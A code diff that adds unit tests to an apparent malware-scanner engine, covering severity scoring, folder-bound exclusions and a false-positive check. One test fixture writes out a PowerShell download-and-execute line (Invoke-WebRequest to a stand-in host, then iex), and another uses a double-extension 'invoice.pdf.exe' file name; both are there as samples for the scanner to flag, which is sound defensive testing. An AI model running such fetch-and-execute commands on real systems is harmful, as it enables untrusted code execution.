@@ -61,6 +61,15 @@ def test_harmless_script(tmp_path):
     assert engine().scan_file(f) == []
 
 
+def test_weak_script_tricks_are_low_until_combined(tmp_path):
+    a = tmp_path / "a.ps1"
+    a.write_text("Invoke-WebRequest https://example.com/x.zip -OutFile x.zip")
+    assert engine().scan_file(a)[0].severity == "low"
+    b = tmp_path / "b.ps1"
+    b.write_text("iwr https://example.com/x.ps1 | out-file x.ps1\niex($s)")
+    assert engine().scan_file(b)[0].severity == "high"
+
+
 def test_hash_db(tmp_path):
     f = tmp_path / "bad.bin"
     f.write_bytes(b"pretend malware")
@@ -77,6 +86,24 @@ def test_exclusions(tmp_path):
     e = engine()
     e.settings.update({"exclusions": [str(tmp_path)]})
     assert e.scan_file(f) == []
+
+
+def test_exclusion_is_folder_bound(tmp_path):
+    (tmp_path / "keep").mkdir()
+    (tmp_path / "keep2").mkdir()
+    a = tmp_path / "keep" / "invoice.pdf.exe"
+    b = tmp_path / "keep2" / "invoice.pdf.exe"
+    a.write_bytes(b"MZ")
+    b.write_bytes(b"MZ")
+    e = engine()
+    e.settings.update({"exclusions": [str(tmp_path / "keep")]})
+    assert e.scan_file(a) == [] and e.scan_file(b) != []
+
+
+def test_dash_e_inside_word_is_not_encoded_powershell(tmp_path):
+    f = tmp_path / "build.bat"
+    f.write_text("echo some-e " + "a" * 50)
+    assert engine().scan_file(f) == []
 
 
 def test_clamav_output_parsing():
